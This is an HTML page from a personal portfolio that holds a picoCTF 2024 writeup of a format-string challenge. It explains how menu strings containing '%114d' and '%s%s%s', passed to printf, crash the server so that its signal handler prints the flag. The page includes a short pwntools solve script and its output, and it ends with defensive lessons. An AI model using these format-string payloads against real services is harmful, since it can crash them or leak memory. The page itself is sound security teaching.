@@ -1,0 +1,158 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>format-string-0 (picoCTF) — 0dyss3y</title>
+<meta name="description" content="CTF Pwn writeup: an unprotected format string exploited to trigger a controlled SIGSEGV and leak the flag through a signal handler — picoCTF 2024, by 0dyss3y (Shadowalker).">
+<link rel="canonical" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/picoctf-format-string-0.html">
+<link rel="alternate" hreflang="fr" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-format-string-0.html">
+<link rel="alternate" hreflang="en" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/picoctf-format-string-0.html">
+<link rel="alternate" hreflang="x-default" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-format-string-0.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="format-string-0 (picoCTF) — 0dyss3y">
+<meta property="og:description" content="Pwn: an unprotected format string exploited to trigger a controlled SIGSEGV, picoCTF 2024.">
+<meta property="og:url" content="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/picoctf-format-string-0.html">
+<meta property="og:image" content="../../../assets/img/og-image.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/svg+xml" href="../../../assets/img/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../../assets/css/tokens.css">
+<link rel="stylesheet" href="../../../assets/css/base.css">
+<link rel="stylesheet" href="../../../assets/css/components.css">
+</head>
+<body>
+<a class="skip-link" href="#contenu">Skip to content</a>
+<div class="reading-progress" aria-hidden="true"></div>
+<div class="mobile-header">
+  <a href="../../index.html" class="identity-handle mono">0dyss3y</a>
+  <div style="display:flex; gap:.5rem;">
+    <button class="icon-btn" type="button" data-theme-toggle aria-pressed="false" aria-label="Toggle theme">◐</button>
+    <button class="hamburger" type="button" data-menu-toggle aria-expanded="false" aria-controls="sidebar" aria-label="Open menu"><span></span><span></span><span></span></button>
+  </div>
+</div>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="identity">
+      <div class="identity-initials" aria-hidden="true">JK</div>
+      <div class="identity-handle mono">0dyss3y</div>
+      <div class="identity-name">Joël Ekoué Kouvahe</div>
+      <div class="identity-title">AD &amp; Network Pentester · SOC Analyst · Cybersecurity Trainer</div>
+    </div>
+    <div class="identity-links">
+      <a href="https://github.com/Einstein306" target="_blank" rel="noopener">↗ GitHub</a>
+      <a href="https://www.linkedin.com/in/joël-ekoue-kouvahe-562a71261" target="_blank" rel="noopener">↗ LinkedIn</a>
+      <a href="mailto:kouvahejoel4@gmail.com">✉ kouvahejoel4@gmail.com</a>
+    </div>
+    <div class="tag-row" aria-label="Domains covered">
+      <span class="tag" data-type="infra">AD</span><span class="tag" data-type="offensif">PENTEST</span>
+      <span class="tag" data-type="defensif">SIEM</span><span class="tag" data-type="infra">NETWORK</span>
+      <span class="tag" data-type="offensif">WEB</span><span class="tag" data-type="infra">CTF</span>
+    </div>
+    <nav class="main-nav" aria-label="Main navigation">
+      <a href="../../index.html">Home</a>
+      <a href="../../projets.html">Projects</a>
+      <a href="../../writeups.html" aria-current="page">Writeups</a>
+      <a href="../../parcours.html">Journey</a>
+      <a href="../../certifications.html">Certifications</a>
+      <a href="../../a-propos.html">About</a>
+    </nav>
+    <a class="btn btn-block" href="#" aria-disabled="true" title="CV coming soon">↓ Download my CV</a>
+    <div class="sidebar-foot">
+      <div class="lang-switch" role="group" aria-label="Language">
+        <a class="icon-btn" href="../../../writeups/ctf/picoctf-format-string-0.html" data-lang-link="fr">FR</a>
+        <a class="icon-btn is-active" href="picoctf-format-string-0.html" data-lang-link="en" aria-current="true">EN</a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="content" id="contenu">
+    <div class="container">
+      <nav class="breadcrumb" aria-label="Breadcrumb"><a href="../../writeups.html#ctf">Writeups</a> / CTF / format-string-0</nav>
+      <header>
+        <div class="card-meta">
+          <span class="tag" data-type="offensif">PWN</span>
+          <span>picoCTF 2024</span><span>·</span><span>Easy</span><span>·</span><span>Author: Shadowalker</span>
+        </div>
+        <h1>format-string-0</h1>
+        <p class="lede">A "restaurant" menu that passes user input directly to <code>printf</code> as a format string: no need to leak anything — just trigger a controlled crash so the server's <code>SIGSEGV</code> handler prints the flag itself.</p>
+      </header>
+
+      <h2>Context &amp; prompt</h2>
+      <p>Service reachable via <code>nc mimas.picoctf.net &lt;port&gt;</code>, source provided. The program asks two successive menu questions (<code>serve_patrick()</code> then <code>serve_bob()</code>), each restricted to a choice among 3 fixed labels validated by <code>strcmp</code>.</p>
+
+      <h2>Reconnaissance</h2>
+      <pre><code>#define BUFSIZE 32
+#define FLAGSIZE 64
+
+char flag[FLAGSIZE];
+
+void sigsegv_handler(int sig) {
+    printf("\n%s\n", flag);
+    fflush(stdout);
+    exit(1);
+}</code></pre>
+      <p>Two essential details: <code>flag</code> is a global variable loaded into memory at startup (<code>fgets(flag, FLAGSIZE, f)</code> in <code>main</code>), present in memory for the entire execution. And <code>signal(SIGSEGV, sigsegv_handler)</code> deliberately intercepts memory crashes: instead of letting the program crash normally, the handler is invoked and prints the flag before exiting. The goal, then, isn't to quietly leak a piece of data, but simply to trigger a crash.</p>
+
+      <h2>Approach</h2>
+      <h3>First obstacle — serve_patrick()</h3>
+      <pre><code>char *menu1[3] = {"Breakf@st_Burger", "Gr%114d_Cheese", "Bac0n_D3luxe"};
+scanf("%s", choice1);
+if (!on_menu(choice1, menu1, 3)) {
+    // refus
+} else {
+    int count = printf(choice1);        // format string vulnérable
+    if (count > 2 * BUFSIZE) {
+        serve_bob();
+    }
+}</code></pre>
+      <p><code>on_menu()</code> checks with <code>strcmp</code> that the input matches exactly one of the three menu strings: there's no way to freely craft a format string, you have to pick from the 3 options on offer. <code>printf(choice1)</code> returns the number of characters printed (standard <code>printf</code> behavior, often forgotten): that count has to exceed <code>2 * BUFSIZE = 64</code> to unlock <code>serve_bob()</code>.</p>
+      <p>Of the 3 options: <code>Breakf@st_Burger</code> and <code>Bac0n_D3luxe</code> contain no <code>%</code> at all, so the count stays too low. <code>Gr%114d_Cheese</code> contains <code>%114d</code>, which asks <code>printf</code> to print an integer (pulled at random off the stack, since no real argument was supplied) padded with spaces to a minimum width of 114 characters — the total comfortably clears 64, unlocking <code>serve_bob()</code>. Only the number of characters produced matters here, not the value itself.</p>
+
+      <h3>Second obstacle — serve_bob(), the controlled crash</h3>
+      <pre><code>char *menu2[3] = {"Pe%to_Portobello", "$outhwest_Burger", "Cla%sic_Che%s%steak"};
+scanf("%s", choice2);
+if (!on_menu(choice2, menu2, 3)) {
+    // refus
+} else {
+    printf(choice2);   // toujours pas de "%s" protecteur
+}</code></pre>
+      <p>Of the 3 choices: <code>Pe%to_Portobello</code> only has a mostly-useless <code>%t</code>, <code>$outhwest_Burger</code> has no <code>%</code> at all. <code>Cla%sic_Che%s%steak</code> contains three <code>%s</code> in a row (<code>%s</code>, then <code>%s%s</code>). For each <code>%s</code>, <code>printf</code> reads the "next" available value (here, whatever happens to be sitting in the registers/stack, since no real argument was supplied), treats it as a memory address, and tries to read the string at that address. Nothing guarantees that this "random" value is a valid address; with a single <code>%s</code> you might get lucky and land on a readable stack pointer, but chaining three <code>%s</code> makes it very likely that at least one lands on an invalid address — hence the <code>SIGSEGV</code> that triggers the handler and prints <code>flag</code>.</p>
+
+      <h2>Solution</h2>
+      <pre><code>from pwn import *
+
+io = remote("mimas.picoctf.net", 63300)
+
+# Étape 1 : débloquer serve_bob() via le padding %114d
+io.sendlineafter(b"Enter your recommendation: ", b"Gr%114d_Cheese")
+
+# Étape 2 : provoquer le crash avec %s%s%s
+io.sendlineafter(b"Enter your recommendation: ", b"Cla%sic_Che%s%steak")
+
+# Étape 3 : récupérer tout ce que le serveur envoie avant de couper la connexion
+print(io.recvall(timeout=5).decode(errors="ignore"))</code></pre>
+      <pre><code>[+] Opening connection to mimas.picoctf.net on port 63300: Done
+[+] Receiving all data: Done (84B)
+[*] Closed connection to mimas.picoctf.net port 63300
+ClaCla%sic_Che%s%steakic_Che(null)</code></pre>
+      <p>An interesting detail in the raw output: <code>ClaCla%sic_Che%s%steakic_Che(null)</code>. That's the trace of the behavior described above — <code>printf</code> started substituting the <code>%s</code> placeholders with strings read from memory (including a <code>(null)</code>, a "random" pointer that happened to be 0, which glibc prints safely instead of crashing on it immediately), before one of the following <code>%s</code> finally landed on a genuinely invalid address and triggered the <code>SIGSEGV</code>. The flag is printed right after by the handler.</p>
+      <p class="flag-masked">Flag: picoCTF{••••••••••••••••••••••••••••••••••••}</p>
+
+      <h2>What I take away from it</h2>
+      <p><code>printf(variable)</code> is always suspect: the format string must be a constant controlled by the developer, never data coming from the user. <code>printf</code> blindly trusts its format string to know how many arguments to read; if there aren't enough, it reads whatever is lying around in memory. The return value of <code>printf</code> is often overlooked even though it can serve as a validation mechanism on the challenge side. A crash isn't always "just a crash": here, a <code>SIGSEGV</code> handler turns a denial of service into an information leak. Finally, a <code>strcmp</code>-based whitelist doesn't protect against a format string if the allowed values themselves contain <code>%</code> characters.</p>
+
+      <h2>Tools used</h2>
+      <p>Source code review, Python/<code>pwntools</code> (<code>remote</code>, <code>sendlineafter</code>, <code>recvall</code>).</p>
+
+      <p class="signoff">This was Shadowalker…</p>
+    </div>
+    <footer class="site-footer"><div class="container"><nav class="footer-nav" aria-label="Secondary navigation"><a href="../../articles.html">Articles</a></nav>
+      <p>© 2026 Joël Ekoué Kouvahe (0dyss3y).</p></div></footer>
+  </main>
+</div>
+<script src="../../../assets/js/main.js"></script>
+</body>
+</html>
